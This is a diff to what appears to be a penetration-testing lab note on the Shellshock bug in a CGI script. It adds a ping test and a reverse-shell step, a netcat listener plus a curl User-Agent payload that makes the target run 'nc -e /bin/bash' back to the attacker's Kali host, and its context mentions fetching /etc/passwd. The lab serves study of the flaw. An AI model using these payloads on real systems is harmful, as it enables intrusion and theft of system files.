@@ -40,4 +40,10 @@ Create [filename].cgi file in /usr/lib/cgi-bin (sudo) with the following:
     * This downloads a copy of the vulnerable server's /etc/passwd file and saves it to the local machine.
 
 ## Remote Shell with Curl and Netcat
-Use curl to make the target ping back to the Kali system: `curl -v -A "() { test;}; /bin/ping [IP address -c3" [URL]`
+Quick Test with Ping:
+* Use curl to make the target ping back to the Kali system: `curl -v -A "() { test;}; /bin/ping [IP address -c3" [URL]`
+
+Reverse Shell:
+* Listen on Kali: `nc -lnvp 4444`
+* Use curl to make the vulnerable target connect: `curl -v -A "() { test;}; nc [Kali IP] 4444 -e /bin/bash" [URL]`
+* **SUCCESS** (?)
